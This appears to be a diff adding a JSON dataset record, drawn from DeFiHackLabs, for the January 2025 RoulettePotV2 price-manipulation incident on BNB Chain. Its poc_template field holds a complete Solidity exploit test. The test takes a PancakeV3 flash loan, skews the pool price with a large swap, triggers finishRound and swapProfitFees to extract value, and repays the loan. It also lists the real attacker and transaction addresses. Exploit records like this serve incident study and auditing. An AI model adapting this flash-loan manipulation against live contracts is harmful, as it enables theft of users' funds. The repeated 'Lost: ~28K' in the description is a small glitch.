@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250111_roulettepotv2",
+  "slug": "roulettepotv2_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "RoulettePotV2",
+  "attack_date": "2025-01-11",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RoulettePotV2 - Price Manipulation - Lost: ~28K - Lost: ~28K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : ~28K\n// Attacker : https://bscscan.com/address/0x0000000000004f3d8aaf9175fd824cb00ad4bf80\n// Attack Contract : https://bscscan.com/address/0x000000000000bb1b11e5ac8099e92e366b64c133\n// Vulnerable Contract : https://bscscan.com/address/0xf573748637e0576387289f1914627d716927f90f\n// Attack Tx : https://bscscan.com/tx/0xd9e0014a32d96cfc8b72864988a6e1664a9b6a2e90aeaa895fcd42da11cc3490\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xf573748637e0576387289f1914627d716927f90f#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : https://x.com/TenArmorAlert/status/1878008055717376068\n// Hacking God : \npragma solidity ^0.8.0;\n\nimport \"../interface.sol\";\n\ninterface IRoulettePotV2 {\n    function finishRound() external;\n    function swapProfitFees() external;\n}\n\ncontract RoulettePotV2 is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 45_668_285;\n    address internal constant PancakeV3Pool = 0x172fcD41E0913e95784454622d1c3724f546f849;\n    address internal constant PancakeSwap = 0x824eb9faDFb377394430d2744fa7C42916DE3eCe;\n    address internal constant RoulettePotV2 = 0xf573748637E0576387289f1914627d716927F90f;\n    address internal constant WBNB = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\n    address internal constant LINK = 0xF8A0BF9cF54Bb92F17374d9e9A321E6a111a51bD;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(WBNB);\n    }\n\n    function testExploit() public balanceLog {\n        address recipient = PancakeSwap;\n        uint256 amount0 = 0;\n        uint256 amount1 = 4_203_732_130_200_000_000_000;\n        bytes memory data = abi.encode(amount1);\n        IPancakeV3Pool(PancakeV3Pool).flash(recipient, amount0, amount1, data);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes memory data) external {\n        uint256 amount = abi.decode(data, (uint256));\n\n        uint256 amount0Out = 0;\n        uint256 amount1Out = 17_527_795_283_271_427_200_665;\n        address to = address(this);\n        IUniswapV2Pair(PancakeSwap).swap(amount0Out, amount1Out, to, new bytes(0));\n\n        IRoulettePotV2(RoulettePotV2).finishRound();\n\n        IRoulettePotV2(RoulettePotV2).swapProfitFees();\n\n        uint256 balance = IERC20(LINK).balanceOf(address(this));\n        IERC20(LINK).transfer(PancakeSwap, balance);\n\n        amount0Out = 4_243_674_096_928_729_821_513;\n        amount1Out = 0;\n        IUniswapV2Pair(PancakeSwap).swap(amount0Out, amount1Out, to, new bytes(0));\n\n        IERC20(WBNB).transfer(PancakeV3Pool, amount+fee1);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-01/RoulettePotV2_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~28K"
+  }
+}
